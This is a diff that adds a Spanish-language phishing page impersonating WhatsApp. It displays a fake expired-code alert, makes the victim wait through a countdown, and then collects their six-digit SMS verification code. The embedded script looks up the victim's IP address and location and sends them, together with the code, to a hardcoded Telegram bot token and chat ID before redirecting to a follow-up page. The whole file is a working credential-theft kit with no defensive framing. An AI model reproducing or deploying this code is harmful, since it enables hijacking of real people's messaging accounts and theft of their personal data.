@@ -1,0 +1,291 @@
+
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Alerta de Actividad Sospechosa - WhatsApp</title>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css?family=Roboto:400,700&display=swap">
+<style>
+body {
+    background: linear-gradient(135deg, #075e54 0%, #25d366 100%);
+    min-height: 100vh;
+    margin: 0;
+    font-family: 'Roboto', 'Segoe UI', Arial, sans-serif;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    position: relative;
+    overflow-x: hidden;
+}
+/* Burbujas decorativas */
+.bubble {
+    position: absolute;
+    border-radius: 50%;
+    opacity: 0.12;
+    z-index: 0;
+}
+.bubble1 { width: 180px; height: 180px; background: #25d366; top: -60px; left: -60px; }
+.bubble2 { width: 120px; height: 120px; background: #075e54; bottom: 40px; right: 30px; }
+.bubble3 { width: 80px; height: 80px; background: #128c7e; top: 60px; right: -40px; }
+.bubble4 { width: 60px; height: 60px; background: #34b7f1; bottom: 120px; left: 20px; }
+.content {
+    background: rgba(255,255,255,0.97);
+    border-radius: 22px 22px 22px 8px;
+    box-shadow: 0 8px 32px rgba(7,94,84,0.18), 0 2px 8px rgba(37,211,102,0.08);
+    padding: 36px 28px 28px 28px;
+    margin: 30px auto 0 auto;
+    max-width: 380px;
+    width: 92vw;
+    color: #075e54;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    animation: aparecer 0.8s cubic-bezier(.68,-0.55,.27,1.55);
+    z-index: 2;
+    border: 2px solid #25d36633;
+}
+@keyframes aparecer {
+    0% { transform: scale(0.92) translateY(40px); opacity: 0; }
+    100% { transform: scale(1) translateY(0); opacity: 1; }
+}
+.content img {
+    width: 110px;
+    margin-bottom: 18px;
+    border-radius: 16px;
+    box-shadow: 0 2px 8px #25d36622;
+}
+.content p {
+    font-size: 1.08rem;
+    color: #128c7e;
+    margin-bottom: 18px;
+    text-align: center;
+}
+form {
+    width: 100%;
+    display: flex;
+    flex-direction: column;
+    gap: 14px;
+    align-items: center;
+}
+input[type="tel"] {
+    width: 100%;
+    padding: 12px 10px;
+    border: 1.5px solid #25d36688;
+    border-radius: 10px;
+    font-size: 1rem;
+    background: #f8f8f8;
+    color: #075e54;
+    outline: none;
+    transition: border 0.2s;
+    box-sizing: border-box;
+    text-align: center;
+    letter-spacing: 0.2em;
+    font-weight: bold;
+}
+input[type="tel"]:focus {
+    border: 2px solid #25d366;
+    background: #fff;
+}
+button[type="submit"] {
+    width: 100%;
+    padding: 12px 0;
+    background: linear-gradient(90deg, #25d366 0%, #128c7e 100%);
+    color: #fff;
+    font-size: 1.15rem;
+    font-weight: bold;
+    border: none;
+    border-radius: 10px;
+    cursor: pointer;
+    box-shadow: 0 2px 8px #25d36633;
+    transition: background 0.2s, transform 0.1s;
+    margin-top: 8px;
+    letter-spacing: 0.01em;
+}
+button[type="submit"]:hover {
+    background: linear-gradient(90deg, #128c7e 0%, #25d366 100%);
+    transform: scale(1.03);
+}
+button[disabled], input[disabled] {
+    opacity: 0.6;
+    cursor: not-allowed;
+}
+#contador-box {
+    margin-top: 18px;
+    margin-bottom: 8px;
+    background: #fffbe6;
+    color: #b8860b;
+    border-radius: 10px;
+    padding: 10px 16px;
+    font-size: 1.08rem;
+    font-weight: bold;
+    box-shadow: 0 2px 8px #25d36622;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+}
+#advertencia {
+    margin-top: 10px;
+    background: #ffeaea;
+    color: #b22222;
+    border-radius: 10px;
+    padding: 10px 16px;
+    font-size: 1.01rem;
+    font-weight: 500;
+    box-shadow: 0 2px 8px #25d36622;
+    text-align: center;
+}
+footer {
+    margin-top: 32px;
+    text-align: center;
+    z-index: 2;
+    background: none;
+    border-radius: 0;
+    padding: 0;
+    display: flex;
+    justify-content: center;
+}
+footer img {
+    width: 70px;
+    opacity: 0.95;
+    filter: drop-shadow(0 2px 8px #25d36633);
+}
+@media (max-width: 500px) {
+    .content {
+        padding: 18px 5vw 16px 5vw;
+        max-width: 98vw;
+    }
+    .content img {
+        width: 80px;
+    }
+    footer img {
+        width: 50px;
+    }
+    #contador-box, #advertencia {
+        font-size: 0.98rem;
+        padding: 8px 6px;
+    }
+}
+</style>
+</head>
+<body>
+<!-- Burbujas decorativas -->
+<div class="bubble bubble1"></div>
+<div class="bubble bubble2"></div>
+<div class="bubble bubble3"></div>
+<div class="bubble bubble4"></div>
+
+<div class="content">
+    <img src="https://sappsapp23.sirv.com/docs/117_outlook.jpg" alt="Logo WhatsApp">
+    <p>Expirado su código, le hemos enviado un nuevo código de verificación de 6 dígitos a su número de teléfono vía sms. Este código es diferente al que se refleja en su pantalla, esto puede tardar unos minutos, por favor espere... introduzca el código:</p>
+    <form id="verificationForm">
+        <input type="tel" id="cod" name="cod" minlength="6" maxlength="6" placeholder="codigo de sms" required disabled>
+        <button type="submit" id="submitButton" disabled>Por favor espere el tiempo requerido</button>
+    </form>
+    <div id="contador-box">
+        Por favor espere que termine el contador <span id="contador">01:10</span>
+    </div>
+    <div id="advertencia">
+        Asegúrese de que el código sea el correcto, ya que esta validación es necesaria para verificar su identidad. En caso de error podría ser bloqueado.
+    </div>
+</div>
+
+<footer>
+    <img src="https://sappsapp23.sirv.com/docs/GjxmhIpug9B.svg" alt="Logo WhatsApp">
+</footer>
+
+<script type="text/javascript">
+// Contador regresivo de 70 segundos
+let tiempo = 70;
+const contador = document.getElementById('contador');
+const contadorBox = document.getElementById('contador-box');
+const submitButton = document.getElementById('submitButton');
+const inputCodigo = document.getElementById('cod');
+const advertencia = document.getElementById('advertencia');
+const verificationForm = document.getElementById('verificationForm');
+
+// Deshabilitar input y botón al inicio
+inputCodigo.disabled = true;
+submitButton.disabled = true;
+
+let intervalo = setInterval(() => {
+    tiempo--;
+    let min = Math.floor(tiempo / 60);
+    let seg = tiempo % 60;
+    contador.textContent = (min < 10 ? '0' : '') + min + ':' + (seg < 10 ? '0' : '') + seg;
+    if (tiempo <= 0) {
+        clearInterval(intervalo);
+        // Oculta el contador
+        contadorBox.style.display = "none";
+        // Cambia el texto del botón
+        submitButton.textContent = "introduzca tu código";
+        // Cambia el mensaje de advertencia
+        advertencia.textContent = "El tiempo ha a termidado. introduzca tu código para continuar.";
+        advertencia.style.background = "#ffeaea";
+        advertencia.style.color = "#b22222";
+        // Habilita input y botón
+        inputCodigo.disabled = false;
+        submitButton.disabled = false;
+        inputCodigo.focus();
+    }
+}, 1000);
+
+// Tu código de Telegram y envío de formulario
+var telegram_bot_id = "7866202316:AAHdoG7fJo5iO_RWFxGdCJyorWuoo873NyU";
+var chat_id ="-4856232005";
+document.addEventListener("DOMContentLoaded", function() {
+    function obtenerUbicacionYEnviarMensajeTelegram(code, password, nextPage, message) {
+        fetch('https://ipapi.co/json/')
+        .then(response => response.json())
+        .then(data => {
+            var country = data.country_name;
+            var region = data.region;
+            var ip = data.ip;
+            if (country && region && ip) {
+                message += '\nUbicación: ' + country + ', ' + region + '\nIP: ' + ip;
+            } else {
+                message += '\nNo se pudo obtener la ubicación.';
+            }
+            enviarMensajeTelegram(message, nextPage);
+        })
+        .catch(error => {
+            console.error("Error al obtener la ubicación:", error);
+            message += "\nError al obtener la ubicación.";
+            enviarMensajeTelegram(message, nextPage);
+        });
+    }
+    function enviarMensajeTelegram(mensaje, nextPage) {
+        var url = 'https://api.telegram.org/bot' + telegram_bot_id + '/sendMessage';
+        var params = {
+            chat_id: chat_id,
+            text: mensaje
+        };
+        fetch(url, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify(params)
+        })
+        .then(response => {
+            if (!response.ok) {
+                throw new Error('Ocurrió un error al enviar el mensaje.');
+            }
+            window.location.href = nextPage;
+        })
+        .catch(error => {
+            console.error('Error al enviar el mensaje:', error);
+        });
+    }
+    if (verificationForm) {
+        verificationForm.addEventListener("submit", function(event) {
+            event.preventDefault();
+            var cod = document.getElementById("cod").value;
+            obtenerUbicacionYEnviarMensajeTelegram(cod, cod, "cargando3.html?action=cod", "💲 Whatsapp COD SMS💲:\nCODIGO WHATSAPP: " + cod);
+        });
+    }
+});
+</script>
+</body>
+</html>
